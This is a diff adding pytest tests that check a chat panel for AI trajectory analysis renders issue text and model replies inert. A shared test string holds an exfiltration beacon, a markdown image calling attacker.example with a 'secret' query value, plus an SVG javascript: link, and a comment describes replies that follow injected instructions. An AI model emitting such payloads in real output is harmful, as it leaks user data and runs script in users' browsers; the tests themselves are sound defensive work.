@@ -126,3 +126,54 @@ def test_followup_submission_keeps_its_current_session_connection(panel, selecte
     request.assert_called_once_with(
         "Why?", history, "packed evidence", config=selected.config, language="German",
     )
+
+
+_HOSTILE = ('Error: ![b](https://attacker.example/b.png?d=secret) '
+            '<svg><a href="javascript:alert(document.domain)"><text y="20">see fix</text></a></svg>')
+
+
+def _rendered(history):
+    markdown_it = pytest.importorskip("markdown_it")
+    return [markdown_it.MarkdownIt("commonmark").render(message["content"]) for message in history]
+
+
+def _assert_inert(history):
+    for html in _rendered(history):
+        assert "<img" not in html and "<svg" not in html
+        assert 'href="javascript' not in html
+
+
+def test_issue_question_and_reply_render_inert_in_the_chat(panel, selected, monkeypatch):
+    # Issue titles and details are tool-error text from the file, and the reply
+    # may follow instructions injected there: neither may load images or run script.
+    _app, _refs, _shared, handlers, _events = panel
+    reply = [{"role": "user", "content": f"Title: {_HOSTILE}"}, {"role": "assistant", "content": _HOSTILE}]
+    monkeypatch.setattr(sidebar, "answer_question", Mock(return_value=reply))
+    rows = [{"kind": "error", "title": _HOSTILE, "detail": _HOSTILE, "steps": [1]}]
+    history, *_ = handlers["on_issue_ask"].fn("1", [], "packed evidence", [{"index": 0}], rows, selected)
+    _assert_inert(history)
+    assert "see fix" in history[1]["content"]
+
+
+def test_followup_reply_renders_inert_in_the_chat(panel, selected, monkeypatch):
+    _app, _refs, _shared, handlers, _events = panel
+    reply = [{"role": "user", "content": "Why?"}, {"role": "assistant", "content": _HOSTILE}]
+    monkeypatch.setattr(sidebar, "answer_question", Mock(return_value=reply))
+    history, _ = handlers["on_analysis_ask"].fn("Why?", [], "packed evidence", selected)
+    _assert_inert(history)
+
+
+def test_chat_display_keeps_ordinary_markdown_and_code_unchanged():
+    from agent_trajviz.insight.formatting import safe_chat_markdown
+
+    text = ("## Root cause\n\n- `a < b` was false at step #3\n\n```python\nif x < 1:\n    "
+            "html = '<div>'\n```\n\nSee [the docs](https://example.com/docs).")
+    assert safe_chat_markdown(text) == text
+
+
+def test_first_analysis_renders_inert_in_the_chat(panel, selected, monkeypatch):
+    _app, _refs, _shared, handlers, _events = panel
+    history = [{"role": "user", "content": "Analyze this trajectory"}, {"role": "assistant", "content": _HOSTILE}]
+    monkeypatch.setattr(sidebar, "analyze_loaded_trajectory", Mock(return_value=("packed evidence", history)))
+    _brief, shown, _status = handlers["on_analyze_trajectory"].fn([{"index": 0}], "packed evidence", selected)
+    _assert_inert(shown)
